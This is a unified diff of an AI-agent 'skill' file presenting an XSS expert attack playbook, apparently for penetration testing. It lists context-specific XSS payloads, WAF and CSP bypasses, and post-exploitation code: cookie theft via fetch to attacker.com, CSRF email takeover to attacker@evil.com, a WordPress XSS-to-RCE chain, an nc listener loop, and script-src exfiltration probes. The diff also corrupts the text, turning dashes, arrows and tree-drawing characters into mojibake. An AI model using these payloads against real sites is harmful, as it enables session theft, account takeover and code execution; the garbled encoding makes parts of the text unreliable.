@@ -1,35 +1,36 @@
----
+﻿---
 name: xss-cross-site-scripting
+cwe: [CWE-79]
 description: >-
   XSS playbook. Use when user-controlled content reaches HTML, attributes, JavaScript, DOM sinks, uploads, or multi-context rendering paths.
 ---
 
-# SKILL: Cross-Site Scripting (XSS) — Expert Attack Playbook
+# SKILL: Cross-Site Scripting (XSS) â€” Expert Attack Playbook
 
-> **AI LOAD INSTRUCTION**: This skill covers non-obvious XSS techniques, context-specific payload selection, WAF bypass, CSP bypass, and post-exploitation. Assume the reader already knows `<script>alert(1)</script>` — this file only covers what base models typically miss. For real-world CVE cases, HttpOnly bypass strategies, XS-Leaks side channels, and session fixation attacks, load the companion [SCENARIOS.md](./SCENARIOS.md).
+> **AI LOAD INSTRUCTION**: This skill covers non-obvious XSS techniques, context-specific payload selection, WAF bypass, CSP bypass, and post-exploitation. Assume the reader already knows `<script>alert(1)</script>` â€” this file only covers what base models typically miss. For real-world CVE cases, HttpOnly bypass strategies, XS-Leaks side channels, and session fixation attacks, load the companion [SCENARIOS.md](./SCENARIOS.md).
 
 ## 0. RELATED ROUTING
 
 ### Extended Scenarios
 
 Also load [SCENARIOS.md](./SCENARIOS.md) when you need:
-- Django debug page XSS (CVE-2017-12794) — duplicate key error → unescaped exception → XSS
+- Django debug page XSS (CVE-2017-12794) â€” duplicate key error â†’ unescaped exception â†’ XSS
 - UTF-7 XSS for legacy IE environments (`+ADw-script+AD4-`)
-- HttpOnly bypass methodology — proxy-the-browser, session riding, CSRF-via-XSS
-- XS-Leaks side channel attacks — timing oracle, cache probing, `performance.now()` measurement
-- Session fixation via XSS — pre-set session ID before victim login
+- HttpOnly bypass methodology â€” proxy-the-browser, session riding, CSRF-via-XSS
+- XS-Leaks side channel attacks â€” timing oracle, cache probing, `performance.now()` measurement
+- Session fixation via XSS â€” pre-set session ID before victim login
 - DOM clobbering techniques for CSP-restricted environments
 
 ### Advanced Tricks
 
 Also load [ADVANCED_XSS_TRICKS.md](./ADVANCED_XSS_TRICKS.md) when you need:
-- mXSS / DOMPurify bypass — namespace confusion, `<noscript>` parsing differential, form/table restructuring
-- DOM Clobbering — property override via `id`/`name`, HTMLCollection, deep property chains
-- Modern framework XSS — React `dangerouslySetInnerHTML`, Vue `v-html`, Angular `bypassSecurityTrust*`, Next.js SSR
-- Trusted Types bypass — default policy abuse, non-TT sinks, policy passthrough
-- Service Worker XSS persistence — malicious SW registration, fetch interception, post-patch survival
+- mXSS / DOMPurify bypass â€” namespace confusion, `<noscript>` parsing differential, form/table restructuring
+- DOM Clobbering â€” property override via `id`/`name`, HTMLCollection, deep property chains
+- Modern framework XSS â€” React `dangerouslySetInnerHTML`, Vue `v-html`, Angular `bypassSecurityTrust*`, Next.js SSR
+- Trusted Types bypass â€” default policy abuse, non-TT sinks, policy passthrough
+- Service Worker XSS persistence â€” malicious SW registration, fetch interception, post-patch survival
 - PDF/SVG/MathML XSS vectors, polyglot payloads, browser-specific tricks
-- XS-Leaks & side channels — timing oracle, frame counting, cache probing, error event oracle
+- XS-Leaks & side channels â€” timing oracle, frame counting, cache probing, error event oracle
 
 Before broad payload spraying, you can first load:
 
@@ -78,7 +79,7 @@ Identify context **before** picking a payload. Wrong context = wasted attempts.
 
 ## 2. MULTI-REFLECTION ATTACKS
 
-When input reflects in **multiple places** on the same page — single payload triggers from all points:
+When input reflects in **multiple places** on the same page â€” single payload triggers from all points:
 
 ```html
 <!-- Double reflection -->
@@ -179,7 +180,7 @@ When there IS a `</script>` tag later in the page:
 ```
 
 ### Angular Expressions (server encodes HTML but AngularJS evaluates)
-When `{{1+1}}` evaluates to `2` on page — classic CSTI indicator:
+When `{{1+1}}` evaluates to `2` on page â€” classic CSTI indicator:
 ```javascript
 // Angular 1.x sandbox escape:
 {{constructor.constructor('alert(1)')()}}
@@ -214,20 +215,20 @@ Payload is the **parameter name**, not value.
 
 ### Encoding Chains
 ```
-%253C  → double-encoded <
-%26lt; → HTML entity double-encoding
-<%00h2 → null byte injection
-%0d%0a → CRLF inside tag
+%253C  â†’ double-encoded <
+%26lt; â†’ HTML entity double-encoding
+<%00h2 â†’ null byte injection
+%0d%0a â†’ CRLF inside tag
 ```
-Test sequence: reflect → encoding behavior → identify filter logic → mutate.
+Test sequence: reflect â†’ encoding behavior â†’ identify filter logic â†’ mutate.
 
 ### Tag Mutation (blacklist bypass)
 ```html
-<ScRipt>  ← case variation
-</script/x>  ← trailing garbage
-<script  ← incomplete (relies on later >)
-<%00iframe  ← null byte
-<svg/onload=  ← slash instead of space
+<ScRipt>  â† case variation
+</script/x>  â† trailing garbage
+<script  â† incomplete (relies on later >)
+<%00iframe  â† null byte
+<svg/onload=  â† slash instead of space
 ```
 
 ### Fragmented Injection (strip-tags bypass)
@@ -257,9 +258,9 @@ Filter strips `<x>...</x>`:
 ```
 &lt;svg/onload&equals;alert(1)&gt;
 ```
-Check: profile fields, display names, forum posts — anywhere data is stored, then re-rendered in a different context (e.g., admin panel vs user-facing).
+Check: profile fields, display names, forum posts â€” anywhere data is stored, then re-rendered in a different context (e.g., admin panel vs user-facing).
 
-**Stored → Admin context XSS**: most impactful — sign up with crafted username, wait for admin to view user list.
+**Stored â†’ Admin context XSS**: most impactful â€” sign up with crafted username, wait for admin to view user list.
 
 ---
 
@@ -292,7 +293,7 @@ Use **XSS Hunter** or similar blind XSS platform for automated collection.
 ### Cookie Steal
 ```javascript
 fetch('//attacker.com/?c='+document.cookie)
-// HttpOnly protected cookies → not stealable via JS, need CSRF or session fixation instead
+// HttpOnly protected cookies â†’ not stealable via JS, need CSRF or session fixation instead
 ```
 
 ### Keylogger
@@ -314,7 +315,7 @@ f.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
 f.send('email=attacker@evil.com&csrf='+token);
 ```
 
-### WordPress XSS → RCE (admin session + Hello Dolly plugin):
+### WordPress XSS â†’ RCE (admin session + Hello Dolly plugin):
 ```javascript
 p = '/wp-admin/plugin-editor.php?';
 q = 'file=hello.php';
@@ -348,32 +349,32 @@ while :; do printf "j$ "; read c; echo $c | nc -lp 5855 >/dev/null; done
 
 ```
 Test XSS entry point
-├── Input reflected in response?
-│   ├── YES → Identify context (HTML / JS / attr / URL)
-│   │         → Select context-appropriate payload
-│   │         → If blocked → check filter behavior
-│   │         │   → Try encoding, case mutation, fragmentation
-│   │         │   → Check if parameter NAME is reflected (WAF gap)
-│   │         └── Success → escalate (cookie steal / CSRF / RCE)
-│   └── NO  → Is it stored? → Inject blind XSS payload
-│             Is it in DOM? → Check JS source for unsafe sinks
-│                             (innerHTML, eval, document.write, location.href)
-└── CSP present?
-    ├── Check for JSONP endpoints on allow-listed domains
-    ├── Check for AngularJS on CDN allow-list
-    ├── Check for base-uri missing → <base> injection
-    └── Check for unsafe-eval or unsafe-inline exceptions
+â”œâ”€â”€ Input reflected in response?
+â”‚   â”œâ”€â”€ YES â†’ Identify context (HTML / JS / attr / URL)
+â”‚   â”‚         â†’ Select context-appropriate payload
+â”‚   â”‚         â†’ If blocked â†’ check filter behavior
+â”‚   â”‚         â”‚   â†’ Try encoding, case mutation, fragmentation
+â”‚   â”‚         â”‚   â†’ Check if parameter NAME is reflected (WAF gap)
+â”‚   â”‚         â””â”€â”€ Success â†’ escalate (cookie steal / CSRF / RCE)
+â”‚   â””â”€â”€ NO  â†’ Is it stored? â†’ Inject blind XSS payload
+â”‚             Is it in DOM? â†’ Check JS source for unsafe sinks
+â”‚                             (innerHTML, eval, document.write, location.href)
+â””â”€â”€ CSP present?
+    â”œâ”€â”€ Check for JSONP endpoints on allow-listed domains
+    â”œâ”€â”€ Check for AngularJS on CDN allow-list
+    â”œâ”€â”€ Check for base-uri missing â†’ <base> injection
+    â””â”€â”€ Check for unsafe-eval or unsafe-inline exceptions
 ```
 
 ---
 
 ## 10. XSS TESTING PROCESS (ZSEANO METHOD)
 
-1. **Step 1** — Test non-malicious tags: `<h2>`, `<img>`, `<table>` — are they reflected raw?
-2. **Step 2** — Test incomplete tags: `<iframe src=//attacker.com/c=` (no closing `>`) 
-3. **Step 3** — Encoding probes: `<%00h2`, `%0d`, `%0a`, `%09`, `%253C`  
-4. **Step 4** — If filtering `<script>` and `onerror` but NOT `<script ` (without close): `<script src=//attacker.com?c=`
-5. **Step 5** — Blacklist check: does `<svg>` work? Does `<ScRiPt>` work?
-6. Note: **the same filter likely exists elsewhere** — if they filter `<script>` in search, do they filter it in file upload filename? In profile bio?
+1. **Step 1** â€” Test non-malicious tags: `<h2>`, `<img>`, `<table>` â€” are they reflected raw?
+2. **Step 2** â€” Test incomplete tags: `<iframe src=//attacker.com/c=` (no closing `>`) 
+3. **Step 3** â€” Encoding probes: `<%00h2`, `%0d`, `%0a`, `%09`, `%253C`  
+4. **Step 4** â€” If filtering `<script>` and `onerror` but NOT `<script ` (without close): `<script src=//attacker.com?c=`
+5. **Step 5** â€” Blacklist check: does `<svg>` work? Does `<ScRiPt>` work?
+6. Note: **the same filter likely exists elsewhere** â€” if they filter `<script>` in search, do they filter it in file upload filename? In profile bio?
 
 **Key insight**: Filter presence = vulnerability exists, developer tried to patch. Chase that thread across the entire application.
